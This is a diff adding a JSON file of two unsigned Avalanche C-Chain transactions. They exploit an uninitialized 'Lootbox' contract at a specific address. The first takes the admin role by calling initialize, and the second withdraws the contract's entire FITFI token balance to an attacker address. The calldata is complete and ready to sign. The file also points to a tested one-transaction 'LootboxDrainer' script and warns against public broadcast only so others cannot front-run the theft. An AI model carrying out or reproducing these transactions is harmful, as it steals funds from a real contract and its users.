@@ -1,0 +1,39 @@
+{
+  "chain_id": 43114,
+  "chain": "Avalanche C-Chain",
+  "note": "Unsigned reference transactions for the two-step direct-call path. The preferred atomic path is broadcast/script/StepAppExploit.s.sol (LootboxDrainer deployment, one tx, ~268k gas). Do not broadcast on a public endpoint: slot 0 / role takeover is first-caller-wins. Replace 'from' and 'nonce' locally; never store a private key in this file.",
+  "steps": [
+    {
+      "step": 1,
+      "description": "Call initialize(address(0)) on the uninitialized Lootbox implementation from the attacker EOA; grants DEFAULT_ADMIN_ROLE and operator role to msg.sender and sets slot 0 = 1.",
+      "chainId": 43114,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x3760aDa83600ee9D3A59F92F0362EBD9116e3236",
+      "value": "0x0",
+      "gas": "0x249f0",
+      "maxFeePerGas": "0x4a817c896",
+      "maxPriorityFeePerGas": "0x0",
+      "nonce": "<NONCE>",
+      "data": "0xc4d66de80000000000000000000000000000000000000000000000000000000000000000"
+    },
+    {
+      "step": 2,
+      "description": "Call withdraw(FITFI, 11505673000000000000000) on the implementation; transfers the full 11,505.673 FITFI balance to msg.sender.",
+      "chainId": 43114,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x3760aDa83600ee9D3A59F92F0362EBD9116e3236",
+      "value": "0x0",
+      "gas": "0x186a0",
+      "maxFeePerGas": "0x4a817c896",
+      "maxPriorityFeePerGas": "0x0",
+      "nonce": "<NONCE+1>",
+      "data": "0xf3fef3a3000000000000000000000000714f020c54cc9d104b6f4f6998c63ce2a31d188800000000000000000000000000000000000000000000026fb949d9d4f2fa8000"
+    }
+  ],
+  "atomic_alternative": {
+    "description": "Deploy LootboxDrainer(IMPL, FITFI) from attacker EOA; constructor initializes, withdraws and forwards FITFI in the same tx.",
+    "foundry_script": "script/StepAppExploit.s.sol:StepAppExploit",
+    "estimated_gas": 268187,
+    "tested": true
+  }
+}
